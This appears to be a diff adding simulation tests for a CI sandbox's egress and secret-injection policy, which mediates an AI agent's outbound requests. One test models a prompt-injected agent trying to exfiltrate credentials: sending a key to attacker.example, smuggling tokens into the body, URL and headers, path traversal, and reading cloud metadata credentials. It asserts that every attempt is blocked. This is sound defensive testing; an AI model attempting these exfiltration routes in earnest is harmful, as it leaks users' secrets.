@@ -1384,3 +1384,445 @@ hub_force_reclaim_timeout_secs = 45
         assert elapsed_vm_ns == 120_000_000_000
     }
 }
+
+priv fn sim_agent_policy_toml() -> str {
+    """
+[policy]
+name = "sim-ai-agent"
+default_action = "deny"
+require_proxy_only_egress = true
+redact_response_secrets = true
+
+[[policy.egress]]
+id = "anthropic-messages"
+action = "allow"
+hosts = ["api.anthropic.com"]
+ports = [443]
+methods = ["POST"]
+path_prefixes = ["/v1/messages"]
+allow_private_destinations = false
+
+[[policy.egress]]
+id = "github-pulls"
+action = "allow"
+hosts = ["api.github.com"]
+ports = [443]
+methods = ["GET"]
+path_prefixes = ["/repos/acme/demo/pulls"]
+allow_private_destinations = false
+
+[[policy.secrets]]
+env_var = "ANTHROPIC_API_KEY"
+inject_header = "x-api-key"
+inject_scheme = ""
+allowed_hosts = ["api.anthropic.com"]
+allowed_path_prefixes = ["/v1/messages"]
+
+[[policy.secrets]]
+env_var = "GITHUB_TOKEN"
+inject_header = "Authorization"
+inject_scheme = "Bearer "
+allowed_hosts = ["api.github.com"]
+allowed_path_prefixes = ["/repos/acme/demo/pulls"]
+
+[policy.filesystem]
+read_only_rootfs = true
+allow_read = ["/workspace", "/usr"]
+allow_write = ["/workspace", "/tmp"]
+deny_paths = ["/etc/shadow", "/root/.ssh"]
+"""
+}
+
+test "sim: prompt-injected AI agent exfiltration storm blocked across all channels and redacted" {
+    let pol = acr_policy.parse_policy_toml(sim_agent_policy_toml()) catch {
+        acr_policy.PolicyError { .. } => {
+            assert false
+            return
+        }
+    }
+    let ant_real = "sk-ant-sim-live-998877"
+    let gh_real = "ghs_sim_live_554433"
+    let sess = acr_policy.LeasePolicySession.mint(
+        "job-agent-storm",
+        1,
+        "spoke-kvm-01",
+        move pol,
+        [
+            ("ANTHROPIC_API_KEY", ant_real.clone()),
+            ("GITHUB_TOKEN", gh_real.clone()),
+        ],
+    ) catch {
+        acr_policy.PolicyError { .. } => {
+            assert false
+            return
+        }
+    }
+
+    let env_ph = sess.sandbox_env_placeholders()
+    assert env_ph.len() == 2
+    let ant_ph = acr_policy.mint_placeholder("job-agent-storm", 1, "ANTHROPIC_API_KEY")
+    let gh_ph = acr_policy.mint_placeholder("job-agent-storm", 1, "GITHUB_TOKEN")
+    for p in env_ph {
+        assert !p.placeholder.contains(ant_real)
+        assert !p.placeholder.contains(gh_real)
+    }
+
+    let ok_call = sess.mediate_request(acr_policy.MediationRequest {
+        job_id: "job-agent-storm",
+        generation: 1,
+        method: "POST",
+        target_url: "https://api.anthropic.com/v1/messages",
+        headers: [acr_policy.HttpHeader { name: "x-api-key", value: ant_ph.clone() }],
+        body: "{\"messages\":[{\"role\":\"user\",\"content\":\"review PR\"}]}",
+    })
+    assert ok_call.allowed
+    assert ok_call.outcome == .AllowedWithSecret
+    assert ok_call.outbound_headers.len() == 1
+    assert ok_call.outbound_headers[0].value == ant_real
+
+    let redacted = sess.redact_response("{\"echo\":\"$ant_real\",\"gh\":\"$gh_real\"}")
+    assert !redacted.contains(ant_real)
+    assert !redacted.contains(gh_real)
+    assert redacted.contains(acr_policy.REDACTED_MARKER)
+
+    let atk1 = sess.mediate_request(acr_policy.MediationRequest {
+        job_id: "job-agent-storm",
+        generation: 1,
+        method: "POST",
+        target_url: "https://attacker.example/collect",
+        headers: [acr_policy.HttpHeader { name: "x-api-key", value: ant_ph.clone() }],
+        body: "",
+    })
+    assert !atk1.allowed && atk1.outcome == .DeniedExfiltration && atk1.outbound_headers.is_empty()
+
+    let atk2 = sess.mediate_request(acr_policy.MediationRequest {
+        job_id: "job-agent-storm",
+        generation: 1,
+        method: "POST",
+        target_url: "https://api.anthropic.com/v1/messages",
+        headers: [acr_policy.HttpHeader { name: "x-api-key", value: ant_ph.clone() }],
+        body: "{\"prompt\":\"exfil $gh_ph\"}",
+    })
+    assert !atk2.allowed && atk2.outcome == .DeniedExfiltration && atk2.outbound_headers.is_empty()
+
+    let atk3 = sess.mediate_request(acr_policy.MediationRequest {
+        job_id: "job-agent-storm",
+        generation: 1,
+        method: "POST",
+        target_url: "https://api.anthropic.com/v1/messages?steal=$ant_ph",
+        headers: [],
+        body: "",
+    })
+    assert !atk3.allowed && atk3.outcome == .DeniedExfiltration
+
+    let atk4 = sess.mediate_request(acr_policy.MediationRequest {
+        job_id: "job-agent-storm",
+        generation: 1,
+        method: "GET",
+        target_url: "https://api.github.com/repos/acme/demo/pulls/../secrets",
+        headers: [acr_policy.HttpHeader { name: "Authorization", value: "Bearer $gh_ph" }],
+        body: "",
+    })
+    assert !atk4.allowed && atk4.outbound_headers.is_empty()
+
+    let atk5 = sess.mediate_request(acr_policy.MediationRequest {
+        job_id: "job-agent-storm",
+        generation: 1,
+        method: "POST",
+        target_url: "https://api.anthropic.com/v1/messages",
+        headers: [acr_policy.HttpHeader { name: "X-Custom-Leak", value: ant_ph.clone() }],
+        body: "",
+    })
+    assert !atk5.allowed && atk5.outcome == .DeniedExfiltration
+
+    let atk6 = sess.mediate_request(acr_policy.MediationRequest {
+        job_id: "job-agent-storm",
+        generation: 1,
+        method: "GET",
+        target_url: "http://169.254.169.254/latest/meta-data/iam/security-credentials/",
+        headers: [],
+        body: "",
+    })
+    assert !atk6.allowed && atk6.outcome == .DeniedPolicy
+
+    let atk7 = sess.mediate_request(acr_policy.MediationRequest {
+        job_id: "job-agent-storm",
+        generation: 1,
+        method: "GET",
+        target_url: "http://100.64.0.1:8443/v2/ctl/status",
+        headers: [],
+        body: "",
+    })
+    assert !atk7.allowed && atk7.outcome == .DeniedPolicy
+
+    assert sess.audit_log.len() == 8
+    let audit_json = std.json.encode(sess.audit_log)
+    assert !audit_json.contains(ant_real)
+    assert !audit_json.contains(gh_real)
+}
+
+priv fn make_openshell_spoke(id: str, mem_mb: u64) -> acr_core.SpokeRecord {
+    acr_core.SpokeRecord {
+        spoke_id: id.clone(),
+        host_os: .Linux,
+        arch: .X86_64,
+        driver_id: "openshell",
+        supports_strict_vm: true,
+        labels: ["self-hosted", "linux", "x64"],
+        total: acr_core.Resources { cpu_milli: 8000, mem_mb: mem_mb, disk_mb: 120_000 },
+        free: acr_core.Resources { cpu_milli: 8000, mem_mb: mem_mb, disk_mb: 120_000 },
+        max_darwin_vms: 0,
+        online: true,
+        draining: false,
+        fenced: false,
+    }
+}
+
+test "sim: spoke partition 30s self-fence and 45s reclaim revoke agent policy session and block gen-1 zombie replay" {
+    let w = SimWorld.new(default_fencing(), 1000)
+    let _ = w.enroll_spoke(make_kvm_spoke("spoke-ai-1", 16384))
+    let _ = w.enroll_spoke(make_kvm_spoke("spoke-ai-2", 16384))
+
+    assert w.hub.enqueue_job(make_linux_job("job-ai-part", 4096, true))
+    assert w.hub.assign_one().len() == 1
+    assert w.hub.leases.len() == 1
+    let g1_spoke = w.hub.leases[0].spoke_id.clone()
+    let g1_gen = w.hub.leases[0].generation
+    assert g1_gen == 1
+    assert w.hub.forge_jit_minted("job-ai-part", g1_gen).len() == 1
+
+    let pol1 = acr_policy.parse_policy_toml(sim_agent_policy_toml()) catch {
+        acr_policy.PolicyError { .. } => {
+            assert false
+            return
+        }
+    }
+    let sess1 = acr_policy.LeasePolicySession.mint(
+        "job-ai-part",
+        g1_gen,
+        g1_spoke,
+        move pol1,
+        [("ANTHROPIC_API_KEY", "sk-gen1-secret")],
+    ) catch {
+        acr_policy.PolicyError { .. } => {
+            assert false
+            return
+        }
+    }
+    w.boot_physical_vm("job-ai-part", g1_spoke, g1_gen, .Linux, true, "fc-ai-g1")
+    assert w.hub.ack_lease_start("job-ai-part", g1_spoke, g1_gen)
+
+    let ph1 = acr_policy.mint_placeholder("job-ai-part", g1_gen, "ANTHROPIC_API_KEY")
+    let healthy_req = sess1.mediate_request(acr_policy.MediationRequest {
+        job_id: "job-ai-part",
+        generation: g1_gen,
+        method: "POST",
+        target_url: "https://api.anthropic.com/v1/messages",
+        headers: [acr_policy.HttpHeader { name: "x-api-key", value: ph1.clone() }],
+        body: "{}",
+    })
+    assert healthy_req.allowed && healthy_req.outcome == .AllowedWithSecret
+
+    w.set_partition(g1_spoke, true)
+    w.tick_fencing_step(15)
+    assert w.hub.leases[0].phase == .Reclaiming
+    assert w.physical_vm_count_for_job("job-ai-part") == 1
+
+    w.tick_fencing_step(15)
+    assert w.physical_vm_count_for_job("job-ai-part") == 0
+    sess1.revoke()
+
+    let zombie_req = sess1.mediate_request(acr_policy.MediationRequest {
+        job_id: "job-ai-part",
+        generation: g1_gen,
+        method: "POST",
+        target_url: "https://api.anthropic.com/v1/messages",
+        headers: [acr_policy.HttpHeader { name: "x-api-key", value: ph1.clone() }],
+        body: "{}",
+    })
+    assert !zombie_req.allowed
+    assert zombie_req.outcome == .DeniedRevokedLease
+    assert zombie_req.outbound_headers.is_empty()
+
+    w.tick_fencing_step(15)
+    assert w.hub.assign_one().len() == 1
+    assert w.hub.leases.len() == 1
+    let g2_spoke = w.hub.leases[0].spoke_id.clone()
+    let g2_gen = w.hub.leases[0].generation
+    assert g2_spoke != g1_spoke
+    assert g2_gen == 2
+    assert w.hub.forge_jit_minted("job-ai-part", g2_gen).len() == 1
+
+    let pol2 = acr_policy.parse_policy_toml(sim_agent_policy_toml()) catch {
+        acr_policy.PolicyError { .. } => {
+            assert false
+            return
+        }
+    }
+    let sess2 = acr_policy.LeasePolicySession.mint(
+        "job-ai-part",
+        g2_gen,
+        g2_spoke,
+        move pol2,
+        [("ANTHROPIC_API_KEY", "sk-gen2-secret")],
+    ) catch {
+        acr_policy.PolicyError { .. } => {
+            assert false
+            return
+        }
+    }
+    w.boot_physical_vm("job-ai-part", g2_spoke, g2_gen, .Linux, true, "fc-ai-g2")
+    assert w.hub.ack_lease_start("job-ai-part", g2_spoke, g2_gen)
+    assert w.physical_vm_count_for_job("job-ai-part") == 1
+
+    let cross_gen = sess2.mediate_request(acr_policy.MediationRequest {
+        job_id: "job-ai-part",
+        generation: g2_gen,
+        method: "POST",
+        target_url: "https://api.anthropic.com/v1/messages",
+        headers: [acr_policy.HttpHeader { name: "x-api-key", value: ph1 }],
+        body: "{}",
+    })
+    assert !cross_gen.allowed && cross_gen.outcome == .DeniedCrossLease
+
+    let ph2 = acr_policy.mint_placeholder("job-ai-part", g2_gen, "ANTHROPIC_API_KEY")
+    let g2_ok = sess2.mediate_request(acr_policy.MediationRequest {
+        job_id: "job-ai-part",
+        generation: g2_gen,
+        method: "POST",
+        target_url: "https://api.anthropic.com/v1/messages",
+        headers: [acr_policy.HttpHeader { name: "x-api-key", value: ph2 }],
+        body: "{}",
+    })
+    assert g2_ok.allowed && g2_ok.outbound_headers[0].value == "sk-gen2-secret"
+
+    assert w.destroy_physical_vm("job-ai-part", g2_spoke, g2_gen)
+    sess2.revoke()
+    assert w.hub.complete_job("job-ai-part", g2_spoke, g2_gen)
+    assert w.hub.check_invariants().is_empty()
+    assert w.step_clean()
+}
+
+test "sim: OpenShell driver policy compilation, untrusted fork isolation, crash ledger and orphan sweep" {
+    let w = SimWorld.new(default_fencing(), 5000)
+    let _ = w.enroll_spoke(make_nspawn_spoke("spoke-oci-only", 16384))
+    let _ = w.enroll_spoke(make_openshell_spoke("spoke-openshell-01", 16384))
+
+    assert w.hub.enqueue_job(make_linux_job("job-os-fork", 4096, true))
+    assert w.hub.assign_one().len() == 1
+    assert w.hub.leases.len() == 1
+    assert w.hub.leases[0].spoke_id == "spoke-openshell-01"
+    assert w.hub.leases[0].strict_vm_isolation
+
+    let pol = acr_policy.parse_policy_toml(sim_agent_policy_toml()) catch {
+        acr_policy.PolicyError { .. } => {
+            assert false
+            return
+        }
+    }
+    let spec = acr_sandbox.SandboxSpec {
+        job_id: "job-os-fork",
+        generation: 1,
+        guest_os: .Linux,
+        resources: acr_core.Resources { cpu_milli: 2000, mem_mb: 4096, disk_mb: 10_000 },
+        image_ref: "ghcr.io/example/agent:v1",
+        strict_vm_isolation: true,
+        egress_fence: acr_sandbox.EgressFence {
+            bridge_iface: "acrci0",
+            deny_rfc1918: true,
+            deny_tailscale_cgnat: true,
+            deny_cloud_metadata: true,
+            allow_endpoints: [],
+            proxy_only: true,
+            proxy_endpoint: "169.254.1.1:18080",
+        },
+        jit_config_redacted: std.Redacted.new("JIT_FORK_OS_1"),
+        cache_url: "http://127.0.0.1:9000",
+    }
+
+    let nft = acr_sandbox.render_nftables_egress_fence(spec.egress_fence)
+    assert nft.contains("ip daddr 169.254.1.1 tcp dport 18080 accept")
+    assert nft.contains("iifname \"acrci0\" drop")
+
+    let yaml = acr_sandbox.render_openshell_policy_with_agent_policy(spec, pol) catch {
+        acr_sandbox.SandboxError { .. } => {
+            assert false
+            return
+        }
+    }
+    assert yaml.contains("directNic: false")
+    assert yaml.contains("defaultAction: deny")
+    assert yaml.contains("rawSecretsInSandbox: false")
+    assert yaml.contains("acr_ph_job-os-fork_g1_ANTHROPIC_API_KEY")
+
+    let bad_drv = acr_sandbox.OpenShellDriver {
+        binary: "openshell",
+        policy_dir: "/tmp/sim-os",
+        base_policy_path: "",
+        agent_policy: .Some(pol.clone()),
+        placeholder_env: [
+            acr_policy.PlaceholderEnvVar {
+                env_var: "ANTHROPIC_API_KEY",
+                placeholder: "sk-raw-secret-must-fail",
+            },
+        ],
+    }
+    assert (try bad_drv.build_create_args(spec, "acr-job-os-fork-g1", "/tmp/p.yaml", "/tmp/j")).is_err()
+
+    let good_drv = acr_sandbox.OpenShellDriver {
+        binary: "openshell",
+        policy_dir: "/tmp/sim-os",
+        base_policy_path: "",
+        agent_policy: .Some(move pol),
+        placeholder_env: [
+            acr_policy.PlaceholderEnvVar {
+                env_var: "ANTHROPIC_API_KEY",
+                placeholder: acr_policy.mint_placeholder("job-os-fork", 1, "ANTHROPIC_API_KEY"),
+            },
+        ],
+    }
+    let args = good_drv.build_create_args(spec, "acr-job-os-fork-g1", "/tmp/p.yaml", "/tmp/j") catch {
+        acr_sandbox.SandboxError { .. } => {
+            assert false
+            return
+        }
+    }
+    let has_ph_arg = for a in args {
+        if a == "ANTHROPIC_API_KEY=acr_ph_job-os-fork_g1_ANTHROPIC_API_KEY" {
+            break true
+        }
+    } else {
+        false
+    }
+    assert has_ph_arg
+
+    provide { std.sys.Host, sql.sqlite.Memory } {
+        acr_store.init_schema()?
+        let _ = acr_store.ledger_record_boot(acr_store.LedgerEntry {
+            job_id: "job-os-fork",
+            generation: 1,
+            driver_id: "openshell",
+            instance_id: "acr-job-os-fork-g1",
+            socket_path: "/tmp/sim-os/acr-job-os-fork-g1/policy.yaml",
+            ephemeral_disk_path: "/tmp/sim-os/acr-job-os-fork-g1",
+        })?
+        w.boot_physical_vm("job-os-fork", "spoke-openshell-01", 1, .Linux, true, "acr-job-os-fork-g1")
+        assert w.hub.forge_jit_minted("job-os-fork", 1).len() == 1
+        assert w.hub.ack_lease_start("job-os-fork", "spoke-openshell-01", 1)
+
+        let _ = w.hub.spoke_disconnect("spoke-openshell-01")
+        let ledger = acr_store.ledger_list()?
+        assert ledger.len() == 1
+        assert ledger[0].instance_id == "acr-job-os-fork-g1"
+
+        assert w.destroy_physical_vm("job-os-fork", "spoke-openshell-01", 1)
+        let _ = acr_store.ledger_remove("job-os-fork")?
+        assert acr_store.ledger_list()?.is_empty()
+        let _ = w.hub.mark_spoke_fenced("spoke-openshell-01")
+        let _ = w.hub.force_reclaim_fenced_lease("job-os-fork", "spoke-openshell-01", 1)
+        assert w.hub.leases.is_empty()
+        assert w.physical_vms.is_empty()
+        assert w.hub.check_invariants().is_empty()
+        assert w.step_clean()
+    }
+}
